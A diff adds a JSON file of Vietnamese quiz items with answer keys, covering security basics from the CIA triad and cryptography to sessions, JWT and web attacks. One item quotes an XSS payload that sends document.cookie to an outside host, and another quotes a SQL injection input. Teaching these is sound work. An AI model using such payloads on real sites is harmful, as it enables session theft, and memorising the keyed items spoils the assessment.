@@ -1,0 +1,584 @@
+[
+  {
+    "code": "cmp174_cia_crypto_001",
+    "skill": "sec_cia_crypto",
+    "difficulty": 1,
+    "lesson": "cmp174_cia_crypto_01",
+    "content": "Website trường bị tấn công từ chối dịch vụ (DDoS), sinh viên không truy cập được. Thuộc tính nào trong CIA bị vi phạm?",
+    "options": [
+      {
+        "text": "Sẵn sàng (Availability)",
+        "correct": true,
+        "rationale": "Dữ liệu không bị lộ hay sửa, nhưng người dùng hợp lệ không truy cập được."
+      },
+      {
+        "text": "Bí mật (Confidentiality)",
+        "correct": false,
+        "rationale": "Bí mật bị vi phạm khi dữ liệu lộ cho người không được phép.",
+        "error_code": "cia_triad_mix"
+      },
+      {
+        "text": "Toàn vẹn (Integrity)",
+        "correct": false,
+        "rationale": "Toàn vẹn bị vi phạm khi dữ liệu bị sửa trái phép.",
+        "error_code": "cia_triad_mix"
+      },
+      {
+        "text": "Không thuộc CIA",
+        "correct": false,
+        "rationale": "Mất khả năng phục vụ chính là vi phạm tính sẵn sàng.",
+        "error_code": "cia_triad_mix"
+      }
+    ],
+    "explanation": "Lộ dữ liệu – C, sửa dữ liệu – I, không dùng được – A."
+  },
+  {
+    "code": "cmp174_cia_crypto_002",
+    "skill": "sec_cia_crypto",
+    "difficulty": 2,
+    "lesson": "cmp174_cia_crypto_01",
+    "content": "Với mã hóa bất đối xứng, muốn gửi tin chỉ Bình đọc được, An phải mã hóa bằng khóa nào?",
+    "options": [
+      {
+        "text": "Khóa riêng của An",
+        "correct": false,
+        "rationale": "Mã bằng khóa riêng của An thì ai có khóa công khai của An cũng giải được (đó là chữ ký).",
+        "error_code": "hash_vs_encrypt"
+      },
+      {
+        "text": "Khóa công khai của Bình",
+        "correct": true,
+        "rationale": "Chỉ khóa riêng của Bình mới giải mã được, và chỉ Bình giữ nó."
+      },
+      {
+        "text": "Khóa riêng của Bình",
+        "correct": false,
+        "rationale": "An không bao giờ có khóa riêng của Bình.",
+        "error_code": "hash_vs_encrypt"
+      },
+      {
+        "text": "Khóa công khai của An",
+        "correct": false,
+        "rationale": "Khi đó chỉ An giải mã được, Bình thì không.",
+        "error_code": "hash_vs_encrypt"
+      }
+    ],
+    "explanation": "Mã hóa để giữ bí mật: khóa công khai của người nhận. Ký số: khóa riêng của người gửi."
+  },
+  {
+    "code": "cmp174_cia_crypto_003",
+    "skill": "sec_cia_crypto",
+    "difficulty": 1,
+    "content": "Điểm khác cơ bản giữa hàm băm (SHA-256) và mã hóa (AES) là gì?",
+    "options": [
+      {
+        "text": "Hàm băm giải mã được nếu biết thuật toán",
+        "correct": false,
+        "rationale": "Không có phép giải ngược hàm băm, chỉ có thử đoán.",
+        "error_code": "hash_vs_encrypt"
+      },
+      {
+        "text": "Mã hóa luôn cho đầu ra cùng độ dài",
+        "correct": false,
+        "rationale": "Đầu ra độ dài cố định là đặc điểm của hàm băm.",
+        "error_code": "hash_vs_encrypt"
+      },
+      {
+        "text": "Hàm băm là một chiều, không có khóa để lấy lại dữ liệu gốc; mã hóa giải mã được bằng khóa",
+        "correct": true,
+        "rationale": "Băm dùng kiểm tra toàn vẹn, mã hóa dùng giữ bí mật."
+      },
+      {
+        "text": "Hai khái niệm giống nhau",
+        "correct": false,
+        "rationale": "Mục đích và tính chất khác nhau hoàn toàn.",
+        "error_code": "hash_vs_encrypt"
+      }
+    ],
+    "explanation": "Băm: dữ liệu bất kỳ → chuỗi cố định, đổi 1 bit là kết quả đổi hẳn."
+  },
+  {
+    "code": "cmp174_cia_crypto_004",
+    "skill": "sec_cia_crypto",
+    "difficulty": 2,
+    "content": "Cách lưu mật khẩu người dùng trong cơ sở dữ liệu nào là đúng?",
+    "options": [
+      {
+        "text": "Mã hóa AES rồi lưu",
+        "correct": false,
+        "rationale": "Ai lấy được khóa là giải ra toàn bộ mật khẩu.",
+        "error_code": "hash_vs_encrypt"
+      },
+      {
+        "text": "Lưu nguyên văn cho dễ khôi phục",
+        "correct": false,
+        "rationale": "Lộ cơ sở dữ liệu là lộ mọi mật khẩu.",
+        "error_code": "hash_vs_encrypt"
+      },
+      {
+        "text": "Băm MD5 không muối",
+        "correct": false,
+        "rationale": "MD5 quá nhanh và không muối nên dễ tra bảng có sẵn.",
+        "error_code": "hash_vs_encrypt"
+      },
+      {
+        "text": "Băm bằng bcrypt/argon2 có muối (salt) riêng cho từng người",
+        "correct": true,
+        "rationale": "Hàm băm chậm có muối chống bảng tra sẵn và dò hàng loạt."
+      }
+    ],
+    "explanation": "Hệ thống tốt không biết mật khẩu của bạn; nó chỉ so kết quả băm."
+  },
+  {
+    "code": "cmp174_cia_crypto_005",
+    "skill": "sec_cia_crypto",
+    "difficulty": 2,
+    "content": "Mã hóa đối xứng (AES) có nhược điểm chính nào so với bất đối xứng?",
+    "options": [
+      {
+        "text": "Hai bên phải chia sẻ trước cùng một khóa bí mật một cách an toàn",
+        "correct": true,
+        "rationale": "Bài toán phân phối khóa; bất đối xứng giải quyết bằng khóa công khai."
+      },
+      {
+        "text": "Chậm hơn rất nhiều",
+        "correct": false,
+        "rationale": "Ngược lại, đối xứng nhanh hơn nhiều nên dùng mã hóa dữ liệu lớn.",
+        "error_code": "hash_vs_encrypt"
+      },
+      {
+        "text": "Không giải mã được",
+        "correct": false,
+        "rationale": "Đối xứng giải mã được bằng chính khóa đã dùng mã hóa.",
+        "error_code": "hash_vs_encrypt"
+      },
+      {
+        "text": "Chỉ dùng được cho văn bản",
+        "correct": false,
+        "rationale": "Mã hóa áp dụng cho mọi dữ liệu nhị phân.",
+        "error_code": "hash_vs_encrypt"
+      }
+    ],
+    "explanation": "Thực tế kết hợp: bất đối xứng để trao khóa, đối xứng để mã dữ liệu (như TLS)."
+  },
+  {
+    "code": "cmp174_cia_crypto_006",
+    "skill": "sec_cia_crypto",
+    "difficulty": 3,
+    "content": "Tải file cài đặt kèm mã SHA-256 do trang chính thức công bố. So khớp mã băm giúp bảo đảm điều gì?",
+    "options": [
+      {
+        "text": "Tính bí mật: không ai đọc được file",
+        "correct": false,
+        "rationale": "Băm không mã hóa nội dung file.",
+        "error_code": "cia_triad_mix"
+      },
+      {
+        "text": "Tính toàn vẹn: file không bị sửa hay hỏng so với bản gốc",
+        "correct": true,
+        "rationale": "Đổi 1 byte là mã băm khác hẳn."
+      },
+      {
+        "text": "Tính sẵn sàng: trang tải luôn hoạt động",
+        "correct": false,
+        "rationale": "Băm không liên quan khả năng truy cập.",
+        "error_code": "cia_triad_mix"
+      },
+      {
+        "text": "File chắc chắn không có mã độc",
+        "correct": false,
+        "rationale": "Chỉ bảo đảm giống bản công bố; nếu chính bản gốc có mã độc thì băm vẫn khớp.",
+        "error_code": "hash_vs_encrypt"
+      }
+    ],
+    "explanation": "Băm kiểm tra toàn vẹn; muốn chắc nguồn gốc cần thêm chữ ký số."
+  },
+  {
+    "code": "cmp174_auth_tls_001",
+    "skill": "sec_auth_tls",
+    "difficulty": 1,
+    "lesson": "cmp174_auth_tls_01",
+    "content": "Đăng nhập bằng mật khẩu rồi nhập mã OTP gửi về điện thoại là ví dụ của gì?",
+    "options": [
+      {
+        "text": "Phân quyền (authorization)",
+        "correct": false,
+        "rationale": "Phân quyền là quyết định được làm gì sau khi đã xác thực.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Mã hóa đầu cuối",
+        "correct": false,
+        "rationale": "OTP là yếu tố xác thực, không phải cách mã hóa nội dung.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Xác thực đa yếu tố (MFA)",
+        "correct": true,
+        "rationale": "Kết hợp thứ bạn biết (mật khẩu) với thứ bạn có (điện thoại)."
+      },
+      {
+        "text": "Chữ ký số",
+        "correct": false,
+        "rationale": "Chữ ký số dùng khóa riêng để ký dữ liệu.",
+        "error_code": "hash_vs_encrypt"
+      }
+    ],
+    "explanation": "Ba nhóm yếu tố: biết (mật khẩu), có (điện thoại, khóa cứng), là (vân tay, khuôn mặt)."
+  },
+  {
+    "code": "cmp174_auth_tls_002",
+    "skill": "sec_auth_tls",
+    "difficulty": 2,
+    "lesson": "cmp174_auth_tls_01",
+    "content": "Phần payload của JWT `eyJ...` có đặc điểm gì?",
+    "options": [
+      {
+        "text": "Được mã hóa bí mật, chỉ máy chủ đọc được",
+        "correct": false,
+        "rationale": "JWT thông thường (JWS) không mã hóa payload.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Người dùng sửa được quyền trong payload mà máy chủ vẫn chấp nhận",
+        "correct": false,
+        "rationale": "Sửa payload làm chữ ký không khớp, máy chủ sẽ từ chối.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Chứa mật khẩu để máy chủ kiểm tra lại mỗi lần",
+        "correct": false,
+        "rationale": "Không bao giờ đưa mật khẩu vào token.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Chỉ mã hóa base64, ai cũng đọc được; chữ ký chỉ chống sửa đổi",
+        "correct": true,
+        "rationale": "Không đặt mật khẩu hay dữ liệu nhạy cảm vào payload."
+      }
+    ],
+    "explanation": "JWT = header.payload.signature; tin được vì chữ ký, không phải vì bí mật."
+  },
+  {
+    "code": "cmp174_auth_tls_003",
+    "skill": "sec_auth_tls",
+    "difficulty": 1,
+    "content": "Thuộc tính cookie nào ngăn JavaScript trên trang đọc được cookie phiên?",
+    "options": [
+      {
+        "text": "HttpOnly",
+        "correct": true,
+        "rationale": "Cookie HttpOnly chỉ gửi kèm request, document.cookie không đọc được."
+      },
+      {
+        "text": "Secure",
+        "correct": false,
+        "rationale": "Secure bắt buộc cookie chỉ gửi qua HTTPS, không chặn JavaScript đọc.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Max-Age",
+        "correct": false,
+        "rationale": "Max-Age chỉ đặt thời gian sống.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Path",
+        "correct": false,
+        "rationale": "Path giới hạn đường dẫn được gửi cookie.",
+        "error_code": "auth_session_flaw"
+      }
+    ],
+    "explanation": "Cookie phiên nên có HttpOnly + Secure + SameSite."
+  },
+  {
+    "code": "cmp174_auth_tls_004",
+    "skill": "sec_auth_tls",
+    "difficulty": 2,
+    "content": "Trong HTTPS, chứng chỉ số của máy chủ dùng để làm gì?",
+    "options": [
+      {
+        "text": "Mã hóa toàn bộ dữ liệu bằng khóa công khai suốt phiên",
+        "correct": false,
+        "rationale": "Dữ liệu được mã bằng khóa phiên đối xứng cho nhanh.",
+        "error_code": "hash_vs_encrypt"
+      },
+      {
+        "text": "Chứng minh máy chủ đúng là tên miền đó (do CA ký) và cung cấp khóa công khai để trao đổi khóa",
+        "correct": true,
+        "rationale": "Chống kẻ giả mạo máy chủ ở giữa."
+      },
+      {
+        "text": "Thay thế mật khẩu đăng nhập của người dùng",
+        "correct": false,
+        "rationale": "Chứng chỉ máy chủ xác thực máy chủ, không xác thực người dùng.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Làm trang tải nhanh hơn",
+        "correct": false,
+        "rationale": "Chứng chỉ phục vụ bảo mật, không tăng tốc độ.",
+        "error_code": "auth_session_flaw"
+      }
+    ],
+    "explanation": "TLS: xác thực máy chủ bằng chứng chỉ → thỏa thuận khóa phiên → mã hóa đối xứng."
+  },
+  {
+    "code": "cmp174_auth_tls_005",
+    "skill": "sec_auth_tls",
+    "difficulty": 2,
+    "content": "Người dùng đổi mật khẩu vì nghi bị lộ. Với phiên lưu ở máy chủ (session), bước nào nên làm kèm theo?",
+    "options": [
+      {
+        "text": "Giữ nguyên phiên cũ cho tiện",
+        "correct": false,
+        "rationale": "Phiên bị đánh cắp vẫn dùng được nếu không hủy.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Chỉ đổi tên đăng nhập",
+        "correct": false,
+        "rationale": "Không xử lý được phiên đã bị chiếm.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Hủy mọi phiên đang hoạt động của tài khoản đó",
+        "correct": true,
+        "rationale": "Kẻ tấn công đang giữ phiên cũ sẽ bị đăng xuất ngay."
+      },
+      {
+        "text": "Tắt HTTPS để kiểm tra lưu lượng",
+        "correct": false,
+        "rationale": "Tắt HTTPS làm hệ thống kém an toàn hơn.",
+        "error_code": "auth_session_flaw"
+      }
+    ],
+    "explanation": "Ưu điểm của session phía máy chủ: thu hồi được ngay. JWT thì cần hạn ngắn hoặc danh sách thu hồi."
+  },
+  {
+    "code": "cmp174_auth_tls_006",
+    "skill": "sec_auth_tls",
+    "difficulty": 3,
+    "content": "Vì sao JWT truy cập (access token) thường được đặt hạn dùng ngắn (ví dụ 15 phút)?",
+    "options": [
+      {
+        "text": "Vì payload của JWT tự hỏng sau 15 phút",
+        "correct": false,
+        "rationale": "Hết hạn là do trường exp được máy chủ kiểm tra, không phải token tự hỏng.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Vì chữ ký JWT chỉ đúng trong 15 phút",
+        "correct": false,
+        "rationale": "Chữ ký luôn đúng nếu token không bị sửa; exp mới quyết định hạn dùng.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Vì máy chủ phải tải lại khóa mỗi 15 phút",
+        "correct": false,
+        "rationale": "Thời hạn token không liên quan tới việc tải khóa.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "Vì JWT tự chứa thông tin và khó thu hồi; hạn ngắn giới hạn thiệt hại khi token bị lộ",
+        "correct": true,
+        "rationale": "Máy chủ không lưu trạng thái nên không 'xoá' token được như session."
+      }
+    ],
+    "explanation": "Mô hình phổ biến: access token ngắn hạn + refresh token dài hạn lưu an toàn, thu hồi được."
+  },
+  {
+    "code": "cmp174_web_attacks_001",
+    "skill": "sec_web_attacks",
+    "difficulty": 1,
+    "lesson": "cmp174_owasp_01",
+    "content": "Cách phòng chống SQL Injection hiệu quả nhất là gì?",
+    "options": [
+      {
+        "text": "Dùng truy vấn tham số hóa (prepared statement), không nối chuỗi đầu vào vào SQL",
+        "correct": true,
+        "rationale": "Dữ liệu được gửi riêng, không bao giờ bị hiểu là lệnh SQL."
+      },
+      {
+        "text": "Ẩn thông báo lỗi SQL",
+        "correct": false,
+        "rationale": "Ẩn lỗi chỉ gây khó cho kẻ tấn công, không vá lỗ hổng.",
+        "error_code": "sqli_prevention"
+      },
+      {
+        "text": "Dùng HTTPS",
+        "correct": false,
+        "rationale": "HTTPS mã hóa đường truyền, không ngăn chuỗi độc hại được chèn vào câu SQL.",
+        "error_code": "sqli_prevention"
+      },
+      {
+        "text": "Kiểm tra bằng JavaScript ở trình duyệt",
+        "correct": false,
+        "rationale": "Kẻ tấn công gửi request thẳng tới máy chủ, bỏ qua JavaScript.",
+        "error_code": "sqli_prevention"
+      }
+    ],
+    "explanation": "`cur.execute(\"SELECT * FROM users WHERE email = %s\", (email,))` thay vì nối chuỗi."
+  },
+  {
+    "code": "cmp174_web_attacks_002",
+    "skill": "sec_web_attacks",
+    "difficulty": 2,
+    "lesson": "cmp174_owasp_01",
+    "content": "Trang bình luận hiển thị nguyên văn nội dung người dùng gửi. Ai đó gửi `<script>fetch('//x.io?c='+document.cookie)</script>`. Đây là lỗ hổng gì và sửa thế nào?",
+    "options": [
+      {
+        "text": "SQL Injection; dùng truy vấn tham số hóa",
+        "correct": false,
+        "rationale": "Mã độc nhắm vào trình duyệt người xem, không phải câu SQL.",
+        "error_code": "sqli_prevention"
+      },
+      {
+        "text": "XSS lưu trữ; mã hóa đầu ra (escape HTML) khi hiển thị và đặt cookie HttpOnly",
+        "correct": true,
+        "rationale": "Script chạy trong trình duyệt của mọi người xem bình luận."
+      },
+      {
+        "text": "CSRF; thêm token CSRF vào form",
+        "correct": false,
+        "rationale": "CSRF là giả mạo hành động của nạn nhân; đây là chèn script.",
+        "error_code": "xss_csrf_mix"
+      },
+      {
+        "text": "DDoS; giới hạn số request",
+        "correct": false,
+        "rationale": "Không phải tấn công làm quá tải.",
+        "error_code": "cia_triad_mix"
+      }
+    ],
+    "explanation": "React/Vue tự escape khi hiển thị biến; nguy hiểm khi dùng innerHTML / dangerouslySetInnerHTML."
+  },
+  {
+    "code": "cmp174_web_attacks_003",
+    "skill": "sec_web_attacks",
+    "difficulty": 1,
+    "content": "Câu SQL sau có lỗ hổng gì?\n\n```python\nsql = \"SELECT * FROM users WHERE name = '\" + ten + \"'\"\n```",
+    "options": [
+      {
+        "text": "XSS, vì dùng dấu nháy đơn",
+        "correct": false,
+        "rationale": "Dấu nháy không gây XSS; vấn đề là nối chuỗi vào SQL.",
+        "error_code": "xss_csrf_mix"
+      },
+      {
+        "text": "Không có lỗ hổng nếu dùng HTTPS",
+        "correct": false,
+        "rationale": "HTTPS không ngăn chèn lệnh SQL.",
+        "error_code": "sqli_prevention"
+      },
+      {
+        "text": "SQL Injection, vì nối thẳng đầu vào người dùng vào câu lệnh",
+        "correct": true,
+        "rationale": "Nhập `' OR '1'='1` là lấy được toàn bộ bảng users."
+      },
+      {
+        "text": "CSRF, vì không có token",
+        "correct": false,
+        "rationale": "CSRF liên quan tới form và cookie, không phải câu SQL.",
+        "error_code": "xss_csrf_mix"
+      }
+    ],
+    "explanation": "Mọi giá trị từ người dùng đều phải đi qua tham số của câu truy vấn."
+  },
+  {
+    "code": "cmp174_web_attacks_004",
+    "skill": "sec_web_attacks",
+    "difficulty": 2,
+    "content": "Nạn nhân đang đăng nhập ngân hàng, mở một trang lạ có form ẩn tự gửi `POST /chuyen-tien` tới ngân hàng. Trình duyệt tự gửi kèm cookie phiên. Đây là tấn công gì?",
+    "options": [
+      {
+        "text": "XSS",
+        "correct": false,
+        "rationale": "XSS là chèn script vào chính trang của ngân hàng; ở đây request đến từ trang khác.",
+        "error_code": "xss_csrf_mix"
+      },
+      {
+        "text": "SQL Injection",
+        "correct": false,
+        "rationale": "Không có câu SQL nào bị chèn.",
+        "error_code": "sqli_prevention"
+      },
+      {
+        "text": "Tấn công nghe lén mạng",
+        "correct": false,
+        "rationale": "Kẻ tấn công không cần đọc lưu lượng; trình duyệt nạn nhân tự gửi request.",
+        "error_code": "auth_session_flaw"
+      },
+      {
+        "text": "CSRF (giả mạo request liên trang)",
+        "correct": true,
+        "rationale": "Kẻ tấn công lợi dụng cookie tự động gửi kèm để thực hiện hành động thay nạn nhân."
+      }
+    ],
+    "explanation": "Phòng chống: token CSRF trong form, cookie SameSite=Lax/Strict, xác nhận lại với thao tác nhạy cảm."
+  },
+  {
+    "code": "cmp174_web_attacks_005",
+    "skill": "sec_web_attacks",
+    "difficulty": 2,
+    "content": "Biện pháp nào phòng chống CSRF?",
+    "options": [
+      {
+        "text": "Đặt cookie phiên SameSite=Lax hoặc Strict và dùng token CSRF ngẫu nhiên trong form",
+        "correct": true,
+        "rationale": "Request từ trang khác không có token đúng và không kèm cookie."
+      },
+      {
+        "text": "Escape HTML khi hiển thị bình luận",
+        "correct": false,
+        "rationale": "Đó là biện pháp chống XSS.",
+        "error_code": "xss_csrf_mix"
+      },
+      {
+        "text": "Dùng prepared statement",
+        "correct": false,
+        "rationale": "Đó là biện pháp chống SQL Injection.",
+        "error_code": "sqli_prevention"
+      },
+      {
+        "text": "Băm mật khẩu bằng bcrypt",
+        "correct": false,
+        "rationale": "Băm mật khẩu bảo vệ khi lộ cơ sở dữ liệu, không chặn request giả mạo.",
+        "error_code": "hash_vs_encrypt"
+      }
+    ],
+    "explanation": "API dùng JWT trong header Authorization (không phải cookie) ít bị CSRF vì trình duyệt không tự gửi header đó."
+  },
+  {
+    "code": "cmp174_web_attacks_006",
+    "skill": "sec_web_attacks",
+    "difficulty": 3,
+    "content": "Đội phát triển đã chặn ký tự `'` ở form đăng nhập bằng JavaScript và nói hệ thống \"đã an toàn khỏi SQL Injection\". Nhận định nào đúng?",
+    "options": [
+      {
+        "text": "An toàn vì không nhập được dấu nháy",
+        "correct": false,
+        "rationale": "Chỉ đúng với người dùng bình thường trên trình duyệt.",
+        "error_code": "sqli_prevention"
+      },
+      {
+        "text": "Chưa an toàn: kiểm tra phía trình duyệt bị bỏ qua dễ dàng, phải tham số hóa truy vấn ở máy chủ",
+        "correct": true,
+        "rationale": "Kẻ tấn công gửi request trực tiếp (curl, Postman) không qua JavaScript."
+      },
+      {
+        "text": "An toàn nếu có thêm HTTPS",
+        "correct": false,
+        "rationale": "HTTPS không liên quan tới chèn lệnh SQL.",
+        "error_code": "sqli_prevention"
+      },
+      {
+        "text": "An toàn vì SQL Injection chỉ xảy ra với MySQL",
+        "correct": false,
+        "rationale": "Mọi hệ quản trị dùng câu SQL nối chuỗi đều có thể bị chèn.",
+        "error_code": "sqli_prevention"
+      }
+    ],
+    "explanation": "Nguyên tắc: không tin bất kỳ đầu vào nào; kiểm tra ở client chỉ để tiện cho người dùng."
+  }
+]
